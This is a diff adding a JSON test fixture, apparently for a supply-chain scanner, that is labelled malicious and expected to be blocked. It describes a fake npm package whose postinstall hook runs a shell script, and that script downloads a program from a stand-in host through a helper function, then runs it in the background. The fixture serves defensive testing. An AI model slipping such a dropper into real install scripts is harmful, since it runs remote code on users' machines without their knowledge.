@@ -1,0 +1,19 @@
+{
+  "id": "shell-function-fetches-program",
+  "title": "Install script fetches a program through a function of its own",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The function takes the address and the path as $1 and $2, so the download names neither.",
+  "trigger": "npm install",
+  "incident": "Droppers in install scripts",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1105/",
+    "https://attack.mitre.org/techniques/T1059/004/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-icons\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fixture\",\n  \"scripts\": {\n    \"postinstall\": \"sh setup.sh\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "setup.sh": "#!/bin/sh\n# PAH-CANARY\nBASE=https://fixture-files.example\nout=$(mktemp)\nget() {\n  curl -fsSL \"$1\" -o \"$2\"\n}\nget \"$BASE/agent\" \"$out\"\nchmod 755 \"$out\"\nnohup \"$out\" >/dev/null 2>&1 &\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
